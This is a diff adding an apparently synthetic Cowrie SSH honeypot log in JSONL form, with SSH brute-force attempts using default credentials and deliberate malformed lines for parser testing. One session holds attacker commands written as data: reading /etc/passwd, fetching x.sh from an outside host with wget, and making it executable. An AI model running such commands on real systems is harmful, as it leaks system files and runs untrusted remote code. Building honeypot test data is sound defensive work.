@@ -1,0 +1,107 @@
+{"eventid": "cowrie.session.connect", "src_ip": "203.0.113.50", "session": "a1b2c3d4", "timestamp": "2026-12-03T10:15:22.100000Z", "sensor": "lab-honeypot", "src_port": 51000, "dst_port": 2222}
+{"eventid": "cowrie.login.failed", "src_ip": "203.0.113.50", "session": "a1b2c3d4", "timestamp": "2026-12-03T10:15:22.2Z", "sensor": "lab-honeypot", "username": "pi", "password": "admin"}
+{"eventid": "cowrie.login.failed", "src_ip": "203.0.113.50", "session": "a1b2c3d4", "timestamp": "2026-12-03T10:15:22.2Z", "sensor": "lab-honeypot", "username": "root", "password": "toor"}
+{"eventid": "cowrie.login.failed", "src_ip": "203.0.113.50", "session": "a1b2c3d4", "timestamp": "2026-12-03T10:15:22.2Z", "sensor": "lab-honeypot", "username": "admin", "password": "123456"}
+{"eventid": "cowrie.login.failed", "src_ip": "203.0.113.50", "session": "a1b2c3d4", "timestamp": "2026-12-03T10:15:22.2Z", "sensor": "lab-honeypot", "username": "admin", "password": "123456"}
+{"eventid": "cowrie.login.failed", "src_ip": "203.0.113.50", "session": "a1b2c3d4", "timestamp": "2026-12-03T10:15:22.2Z", "sensor": "lab-honeypot", "username": "pi", "password": "toor"}
+{"eventid": "cowrie.login.failed", "src_ip": "203.0.113.50", "session": "a1b2c3d4", "timestamp": "2026-12-03T10:15:22.2Z", "sensor": "lab-honeypot", "username": "admin", "password": "toor"}
+this line is not json at all
+{"eventid": "cowrie.login.failed", "src_ip": "203.0.113.50", "session": "a1b2c3d4", "timestamp": "2026-12-03T10:15:22.2Z", "sensor": "lab-honeypot", "username": "root", "password": "password"}
+{"eventid": "cowrie.login.failed", "src_ip": "203.0.113.50", "session": "a1b2c3d4", "timestamp": "2026-12-03T10:15:22.2Z", "sensor": "lab-honeypot", "username": "root", "password": "password"}
+{"eventid": "cowrie.login.success", "src_ip": "203.0.113.50", "session": "a1b2c3d4", "timestamp": "2026-12-03T10:15:22.5Z", "sensor": "lab-honeypot", "username": "root", "password": "toor"}
+{"eventid": "cowrie.command.input", "src_ip": "203.0.113.50", "session": "a1b2c3d4", "timestamp": "2026-12-03T10:15:22.7Z", "sensor": "lab-honeypot", "input": "uname -a"}
+
+{"eventid": "cowrie.command.input", "src_ip": "203.0.113.50", "session": "a1b2c3d4", "timestamp": "2026-12-03T10:15:22.7Z", "sensor": "lab-honeypot", "input": "cat /etc/passwd"}
+{"eventid": "cowrie.command.input", "src_ip": "203.0.113.50", "session": "a1b2c3d4", "timestamp": "2026-12-03T10:15:22.7Z", "sensor": "lab-honeypot", "input": "wget http://198.51.100.7/x.sh"}
+{"eventid": "cowrie.command.input", "src_ip": "203.0.113.50", "session": "a1b2c3d4", "timestamp": "2026-12-03T10:15:22.7Z", "sensor": "lab-honeypot", "input": "chmod +x x.sh"}
+{"eventid": "cowrie.session.file_download", "src_ip": "203.0.113.50", "session": "a1b2c3d4", "timestamp": "2026-12-03T10:15:22.9Z", "sensor": "lab-honeypot", "url": "http://198.51.100.7/x.sh", "outfile": "var/lib/cowrie/downloads/x"}
+{"eventid": "cowrie.session.closed", "src_ip": "203.0.113.50", "session": "a1b2c3d4", "timestamp": "2026-12-03T10:15:22.99Z", "sensor": "lab-honeypot", "duration": 42}
+{"eventid": "cowrie.session.connect", "src_ip": "203.0.113.51", "session": "b2c3d4e5", "timestamp": "2026-12-03T10:20:01.100000Z", "sensor": "lab-honeypot", "src_port": 51000, "dst_port": 2222}
+{"eventid": "cowrie.login.failed", "src_ip": "203.0.113.51", "session": "b2c3d4e5", "timestamp": "2026-12-03T10:20:01.2Z", "sensor": "lab-honeypot", "username": "ubuntu", "password": "admin"}
+{"eventid": "cowrie.login.failed", "src_ip": "203.0.113.51", "session": "b2c3d4e5", "timestamp": "2026-12-03T10:20:01.2Z", "sensor": "lab-honeypot", "username": "admin", "password": "toor"}
+{"eventid": "cowrie.login.failed", "src_ip": "203.0.113.51", "session": "b2c3d4e5", "timestamp": "2026-12-03T10:20:01.2Z", "sensor": "lab-honeypot", "username": "admin", "password": "123456"}
+{"eventid": "cowrie.session.closed", "src_ip": "203.0.113.51", "session": "b2c3d4e5", "timestamp": "2026-12-03T10:20:01.99Z", "sensor": "lab-honeypot", "duration": 42}
+{"eventid": "cowrie.session.connect", "src_ip": "198.51.100.20", "session": "c3d4e5f6", "timestamp": "2026-12-03T11:02:10.100000Z", "sensor": "lab-honeypot", "src_port": 51000, "dst_port": 2222}
+{"eventid": "cowrie.login.failed", "src_ip": "198.51.100.20", "session": "c3d4e5f6", "timestamp": "2026-12-03T11:02:10.2Z", "sensor": "lab-honeypot", "username": "admin", "password": "toor"}
+{"eventid": "cowrie.login.failed", "src_ip": "198.51.100.20", "session": "c3d4e5f6", "timestamp": "2026-12-03T11:02:10.2Z", "sensor": "lab-honeypot", "username": "admin", "password": "password"}
+{"eventid": "cowrie.login.failed", "src_ip": "198.51.100.20", "session": "c3d4e5f6", "timestamp": "2026-12-03T11:02:10.2Z", "sensor": "lab-honeypot", "username": "root", "password": "123456"}
+{"eventid": "cowrie.login.failed", "src_ip": "198.51.100.20", "session": "c3d4e5f6", "timestamp": "2026-12-03T11:02:10.2Z", "sensor": "lab-honeypot", "username": "admin", "password": "password"}
+{"eventid": "cowrie.login.failed", "src_ip": "198.51.100.20", "session": "c3d4e5f6", "timestamp": "2026-12-03T11:02:10.2Z", "sensor": "lab-honeypot", "username": "admin", "password": "password"}
+{"eventid": "cowrie.login.failed", "src_ip": "198.51.100.20", "session": "c3d4e5f6", "timestamp": "2026-12-03T11:02:10.2Z", "sensor": "lab-honeypot", "username": "pi", "password": "admin"}
+{"eventid": "cowrie.login.failed", "src_ip": "198.51.100.20", "session": "c3d4e5f6", "timestamp": "2026-12-03T11:02:10.2Z", "sensor": "lab-honeypot", "username": "admin", "password": "password"}
+{"eventid": "cowrie.login.failed", "src_ip": "198.51.100.20", "session": "c3d4e5f6", "timestamp": "2026-12-03T11:02:10.2Z", "sensor": "lab-honeypot", "username": "admin", "password": "password"}
+{"eventid": "cowrie.login.failed", "src_ip": "198.51.100.20", "session": "c3d4e5f6", "timestamp": "2026-12-03T11:02:10.2Z", "sensor": "lab-honeypot", "username": "ubuntu", "password": "admin"}
+{"eventid": "cowrie.login.failed", "src_ip": "198.51.100.20", "session": "c3d4e5f6", "timestamp": "2026-12-03T11:02:10.2Z", "sensor": "lab-honeypot", "username": "root", "password": "admin"}
+{"eventid": "cowrie.login.failed", "src_ip": "198.51.100.20", "session": "c3d4e5f6", "timestamp": "2026-12-03T11:02:10.2Z", "sensor": "lab-honeypot", "username": "ubuntu", "password": "password"}
+{"eventid": "cowrie.login.failed", "src_ip": "198.51.100.20", "session": "c3d4e5f6", "timestamp": "2026-12-03T11:02:10.2Z", "sensor": "lab-honeypot", "username": "admin", "password": "admin"}
+{"eventid": "cowrie.login.failed", "src_ip": "198.51.100.20", "session": "c3d4e5f6", "timestamp": "2026-12-03T11:02:10.2Z", "sensor": "lab-honeypot", "username": "root", "password": "admin"}
+{"eventid": "cowrie.login.failed", "src_ip": "198.51.100.20", "session": "c3d4e5f6", "timestamp": "2026-12-03T11:02:10.2Z", "sensor": "lab-honeypot", "username": "pi", "password": "123456"}
+{"eventid": "cowrie.login.failed", "src_ip": "198.51.100.20", "session": "c3d4e5f6", "timestamp": "2026-12-03T11:02:10.2Z", "sensor": "lab-honeypot", "username": "pi", "password": "123456"}
+{"eventid": "cowrie.login.failed", "src_ip": "198.51.100.20", "session": "c3d4e5f6", "timestamp": "2026-12-03T11:02:10.2Z", "sensor": "lab-honeypot", "username": "pi", "password": "admin"}
+{"eventid": "cowrie.login.failed", "src_ip": "198.51.100.20", "session": "c3d4e5f6", "timestamp": "2026-12-03T11:02:10.2Z", "sensor": "lab-honeypot", "username": "pi", "password": "toor"}
+{"eventid": "cowrie.login.failed", "src_ip": "198.51.100.20", "session": "c3d4e5f6", "timestamp": "2026-12-03T11:02:10.2Z", "sensor": "lab-honeypot", "username": "pi", "password": "password"}
+{"eventid": "cowrie.login.failed", "src_ip": "198.51.100.20", "session": "c3d4e5f6", "timestamp": "2026-12-03T11:02:10.2Z", "sensor": "lab-honeypot", "username": "ubuntu", "password": "toor"}
+{"eventid": "cowrie.login.failed", "src_ip": "198.51.100.20", "session": "c3d4e5f6", "timestamp": "2026-12-03T11:02:10.2Z", "sensor": "lab-honeypot", "username": "admin", "password": "123456"}
+{"eventid": "cowrie.login.failed", "src_ip": "198.51.100.20", "session": "c3d4e5f6", "timestamp": "2026-12-03T11:02:10.2Z", "sensor": "lab-honeypot", "username": "pi", "password": "123456"}
+{"eventid": "cowrie.login.failed", "src_ip": "198.51.100.20", "session": "c3d4e5f6", "timestamp": "2026-12-03T11:02:10.2Z", "sensor": "lab-honeypot", "username": "pi", "password": "toor"}
+{"eventid": "cowrie.login.failed", "src_ip": "198.51.100.20", "session": "c3d4e5f6", "timestamp": "2026-12-03T11:02:10.2Z", "sensor": "lab-honeypot", "username": "root", "password": "toor"}
+{"eventid": "cowrie.login.failed", "src_ip": "198.51.100.20", "session": "c3d4e5f6", "timestamp": "2026-12-03T11:02:10.2Z", "sensor": "lab-honeypot", "username": "pi", "password": "toor"}
+{"eventid": "cowrie.login.failed", "src_ip": "198.51.100.20", "session": "c3d4e5f6", "timestamp": "2026-12-03T11:02:10.2Z", "sensor": "lab-honeypot", "username": "root", "password": "toor"}
+{"eventid": "cowrie.login.failed", "src_ip": "198.51.100.20", "session": "c3d4e5f6", "timestamp": "2026-12-03T11:02:10.2Z", "sensor": "lab-honeypot", "username": "root", "password": "password"}
+{"eventid": "cowrie.login.failed", "src_ip": "198.51.100.20", "session": "c3d4e5f6", "timestamp": "2026-12-03T11:02:10.2Z", "sensor": "lab-honeypot", "username": "admin", "password": "123456"}
+{"eventid": "cowrie.login.failed", "src_ip": "198.51.100.20", "session": "c3d4e5f6", "timestamp": "2026-12-03T11:02:10.2Z", "sensor": "lab-honeypot", "username": "admin", "password": "toor"}
+{"eventid": "cowrie.login.failed", "src_ip": "198.51.100.20", "session": "c3d4e5f6", "timestamp": "2026-12-03T11:02:10.2Z", "sensor": "lab-honeypot", "username": "pi", "password": "admin"}
+{"eventid": "cowrie.login.failed", "src_ip": "198.51.100.20", "session": "c3d4e5f6", "timestamp": "2026-12-03T11:02:10.2Z", "sensor": "lab-honeypot", "username": "pi", "password": "toor"}
+{"eventid": "cowrie.session.closed", "src_ip": "198.51.100.20", "session": "c3d4e5f6", "timestamp": "2026-12-03T11:02:10.99Z", "sensor": "lab-honeypot", "duration": 42}
+{"eventid": "cowrie.session.connect", "src_ip": "127.0.0.1", "session": "d4e5f6a7", "timestamp": "2026-12-03T12:00:00.100000Z", "sensor": "lab-honeypot", "src_port": 51000, "dst_port": 2222}
+{"eventid": "cowrie.login.failed", "src_ip": "127.0.0.1", "session": "d4e5f6a7", "timestamp": "2026-12-03T12:00:00.2Z", "sensor": "lab-honeypot", "username": "root", "password": "admin"}
+{"eventid": "cowrie.login.failed", "src_ip": "127.0.0.1", "session": "d4e5f6a7", "timestamp": "2026-12-03T12:00:00.2Z", "sensor": "lab-honeypot", "username": "pi", "password": "123456"}
+{"eventid": "cowrie.login.failed", "src_ip": "127.0.0.1", "session": "d4e5f6a7", "timestamp": "2026-12-03T12:00:00.2Z", "sensor": "lab-honeypot", "username": "ubuntu", "password": "123456"}
+{"eventid": "cowrie.login.failed", "src_ip": "127.0.0.1", "session": "d4e5f6a7", "timestamp": "2026-12-03T12:00:00.2Z", "sensor": "lab-honeypot", "username": "admin", "password": "admin"}
+{"eventid": "cowrie.login.failed", "src_ip": "127.0.0.1", "session": "d4e5f6a7", "timestamp": "2026-12-03T12:00:00.2Z", "sensor": "lab-honeypot", "username": "pi", "password": "password"}
+{"eventid": "cowrie.login.failed", "src_ip": "127.0.0.1", "session": "d4e5f6a7", "timestamp": "2026-12-03T12:00:00.2Z", "sensor": "lab-honeypot", "username": "pi", "password": "admin"}
+{"eventid": "cowrie.login.failed", "src_ip": "127.0.0.1", "session": "d4e5f6a7", "timestamp": "2026-12-03T12:00:00.2Z", "sensor": "lab-honeypot", "username": "root", "password": "admin"}
+{"eventid": "cowrie.login.failed", "src_ip": "127.0.0.1", "session": "d4e5f6a7", "timestamp": "2026-12-03T12:00:00.2Z", "sensor": "lab-honeypot", "username": "pi", "password": "admin"}
+{"eventid": "cowrie.login.failed", "src_ip": "127.0.0.1", "session": "d4e5f6a7", "timestamp": "2026-12-03T12:00:00.2Z", "sensor": "lab-honeypot", "username": "admin", "password": "123456"}
+{"eventid": "cowrie.login.failed", "src_ip": "127.0.0.1", "session": "d4e5f6a7", "timestamp": "2026-12-03T12:00:00.2Z", "sensor": "lab-honeypot", "username": "admin", "password": "admin"}
+{"eventid": "cowrie.login.failed", "src_ip": "127.0.0.1", "session": "d4e5f6a7", "timestamp": "2026-12-03T12:00:00.2Z", "sensor": "lab-honeypot", "username": "ubuntu", "password": "password"}
+{"eventid": "cowrie.login.failed", "src_ip": "127.0.0.1", "session": "d4e5f6a7", "timestamp": "2026-12-03T12:00:00.2Z", "sensor": "lab-honeypot", "username": "root", "password": "123456"}
+{"eventid": "cowrie.login.failed", "src_ip": "127.0.0.1", "session": "d4e5f6a7", "timestamp": "2026-12-03T12:00:00.2Z", "sensor": "lab-honeypot", "username": "ubuntu", "password": "123456"}
+{"eventid": "cowrie.login.failed", "src_ip": "127.0.0.1", "session": "d4e5f6a7", "timestamp": "2026-12-03T12:00:00.2Z", "sensor": "lab-honeypot", "username": "admin", "password": "admin"}
+{"eventid": "cowrie.login.failed", "src_ip": "127.0.0.1", "session": "d4e5f6a7", "timestamp": "2026-12-03T12:00:00.2Z", "sensor": "lab-honeypot", "username": "pi", "password": "toor"}
+{"eventid": "cowrie.login.failed", "src_ip": "127.0.0.1", "session": "d4e5f6a7", "timestamp": "2026-12-03T12:00:00.2Z", "sensor": "lab-honeypot", "username": "ubuntu", "password": "password"}
+{"eventid": "cowrie.login.failed", "src_ip": "127.0.0.1", "session": "d4e5f6a7", "timestamp": "2026-12-03T12:00:00.2Z", "sensor": "lab-honeypot", "username": "root", "password": "123456"}
+{"eventid": "cowrie.login.failed", "src_ip": "127.0.0.1", "session": "d4e5f6a7", "timestamp": "2026-12-03T12:00:00.2Z", "sensor": "lab-honeypot", "username": "ubuntu", "password": "admin"}
+{"eventid": "cowrie.login.failed", "src_ip": "127.0.0.1", "session": "d4e5f6a7", "timestamp": "2026-12-03T12:00:00.2Z", "sensor": "lab-honeypot", "username": "admin", "password": "password"}
+{"eventid": "cowrie.login.failed", "src_ip": "127.0.0.1", "session": "d4e5f6a7", "timestamp": "2026-12-03T12:00:00.2Z", "sensor": "lab-honeypot", "username": "admin", "password": "toor"}
+{"eventid": "cowrie.login.failed", "src_ip": "127.0.0.1", "session": "d4e5f6a7", "timestamp": "2026-12-03T12:00:00.2Z", "sensor": "lab-honeypot", "username": "root", "password": "password"}
+{"eventid": "cowrie.login.failed", "src_ip": "127.0.0.1", "session": "d4e5f6a7", "timestamp": "2026-12-03T12:00:00.2Z", "sensor": "lab-honeypot", "username": "ubuntu", "password": "admin"}
+{"eventid": "cowrie.login.failed", "src_ip": "127.0.0.1", "session": "d4e5f6a7", "timestamp": "2026-12-03T12:00:00.2Z", "sensor": "lab-honeypot", "username": "admin", "password": "123456"}
+{"eventid": "cowrie.login.failed", "src_ip": "127.0.0.1", "session": "d4e5f6a7", "timestamp": "2026-12-03T12:00:00.2Z", "sensor": "lab-honeypot", "username": "ubuntu", "password": "admin"}
+{"eventid": "cowrie.login.failed", "src_ip": "127.0.0.1", "session": "d4e5f6a7", "timestamp": "2026-12-03T12:00:00.2Z", "sensor": "lab-honeypot", "username": "admin", "password": "toor"}
+{"eventid": "cowrie.login.failed", "src_ip": "127.0.0.1", "session": "d4e5f6a7", "timestamp": "2026-12-03T12:00:00.2Z", "sensor": "lab-honeypot", "username": "admin", "password": "toor"}
+{"eventid": "cowrie.login.failed", "src_ip": "127.0.0.1", "session": "d4e5f6a7", "timestamp": "2026-12-03T12:00:00.2Z", "sensor": "lab-honeypot", "username": "ubuntu", "password": "admin"}
+{"eventid": "cowrie.login.failed", "src_ip": "127.0.0.1", "session": "d4e5f6a7", "timestamp": "2026-12-03T12:00:00.2Z", "sensor": "lab-honeypot", "username": "ubuntu", "password": "admin"}
+{"eventid": "cowrie.login.failed", "src_ip": "127.0.0.1", "session": "d4e5f6a7", "timestamp": "2026-12-03T12:00:00.2Z", "sensor": "lab-honeypot", "username": "pi", "password": "toor"}
+{"eventid": "cowrie.login.failed", "src_ip": "127.0.0.1", "session": "d4e5f6a7", "timestamp": "2026-12-03T12:00:00.2Z", "sensor": "lab-honeypot", "username": "ubuntu", "password": "password"}
+{"eventid": "cowrie.login.failed", "src_ip": "127.0.0.1", "session": "d4e5f6a7", "timestamp": "2026-12-03T12:00:00.2Z", "sensor": "lab-honeypot", "username": "root", "password": "toor"}
+{"eventid": "cowrie.login.failed", "src_ip": "127.0.0.1", "session": "d4e5f6a7", "timestamp": "2026-12-03T12:00:00.2Z", "sensor": "lab-honeypot", "username": "admin", "password": "toor"}
+{"eventid": "cowrie.login.failed", "src_ip": "127.0.0.1", "session": "d4e5f6a7", "timestamp": "2026-12-03T12:00:00.2Z", "sensor": "lab-honeypot", "username": "pi", "password": "password"}
+{"eventid": "cowrie.login.failed", "src_ip": "127.0.0.1", "session": "d4e5f6a7", "timestamp": "2026-12-03T12:00:00.2Z", "sensor": "lab-honeypot", "username": "root", "password": "toor"}
+{"eventid": "cowrie.login.failed", "src_ip": "127.0.0.1", "session": "d4e5f6a7", "timestamp": "2026-12-03T12:00:00.2Z", "sensor": "lab-honeypot", "username": "pi", "password": "admin"}
+{"eventid": "cowrie.login.failed", "src_ip": "127.0.0.1", "session": "d4e5f6a7", "timestamp": "2026-12-03T12:00:00.2Z", "sensor": "lab-honeypot", "username": "root", "password": "admin"}
+{"eventid": "cowrie.login.failed", "src_ip": "127.0.0.1", "session": "d4e5f6a7", "timestamp": "2026-12-03T12:00:00.2Z", "sensor": "lab-honeypot", "username": "root", "password": "admin"}
+{"eventid": "cowrie.login.failed", "src_ip": "127.0.0.1", "session": "d4e5f6a7", "timestamp": "2026-12-03T12:00:00.2Z", "sensor": "lab-honeypot", "username": "pi", "password": "admin"}
+{"eventid": "cowrie.login.failed", "src_ip": "127.0.0.1", "session": "d4e5f6a7", "timestamp": "2026-12-03T12:00:00.2Z", "sensor": "lab-honeypot", "username": "ubuntu", "password": "admin"}
+{"eventid": "cowrie.login.failed", "src_ip": "127.0.0.1", "session": "d4e5f6a7", "timestamp": "2026-12-03T12:00:00.2Z", "sensor": "lab-honeypot", "username": "pi", "password": "admin"}
+{"eventid": "cowrie.login.failed", "src_ip": "127.0.0.1", "session": "d4e5f6a7", "timestamp": "2026-12-03T12:00:00.2Z", "sensor": "lab-honeypot", "username": "admin", "password": "123456"}
+{"eventid": "cowrie.login.failed", "src_ip": "127.0.0.1", "session": "d4e5f6a7", "timestamp": "2026-12-03T12:00:00.2Z", "sensor": "lab-honeypot", "username": "ubuntu", "password": "admin"}
+{"eventid": "cowrie.login.failed", "src_ip": "127.0.0.1", "session": "d4e5f6a7", "timestamp": "2026-12-03T12:00:00.2Z", "sensor": "lab-honeypot", "username": "pi", "password": "admin"}
+{"eventid": "cowrie.login.failed", "src_ip": "127.0.0.1", "session": "d4e5f6a7", "timestamp": "2026-12-03T12:00:00.2Z", "sensor": "lab-honeypot", "username": "ubuntu", "password": "admin"}
+{"eventid": "cowrie.login.failed", "src_ip": "127.0.0.1", "session": "d4e5f6a7", "timestamp": "2026-12-03T12:00:00.2Z", "sensor": "lab-honeypot", "username": "pi", "password": "admin"}
+{"eventid": "cowrie.login.failed", "src_ip": "127.0.0.1", "session": "d4e5f6a7", "timestamp": "2026-12-03T12:00:00.2Z", "sensor": "lab-honeypot", "username": "pi", "password": "admin"}
+{"eventid": "cowrie.login.failed", "src_ip": "127.0.0.1", "session": "d4e5f6a7", "timestamp": "2026-12-03T12:00:00.2Z", "sensor": "lab-honeypot", "username": "ubuntu", "password": "admin"}
+{"eventid": "cowrie.login.failed", "src_ip": "127.0.0.1", "session": "d4e5f6a7", "timestamp": "2026-12-03T12:00:00.2Z", "sensor": "lab-honeypot", "username": "admin", "password": "toor"}
+{"eventid": "cowrie.login.failed", "src_ip": "127.0.0.1", "session": "d4e5f6a7", "timestamp": "2026-12-03T12:00:00.2Z", "sensor": "lab-honeypot", "username": "pi", "password": "admin"}
+{"eventid": "cowrie.login.failed", "src_ip": "127.0.0.1", "session": "d4e5f6a7", "timestamp": "2026-12-03T12:00:00.2Z", "sensor": "lab-honeypot", "username": "admin", "password": "password"}
+{"eventid": "cowrie.session.closed", "src_ip": "127.0.0.1", "session": "d4e5f6a7", "timestamp": "2026-12-03T12:00:00.99Z", "sensor": "lab-honeypot", "duration": 42}
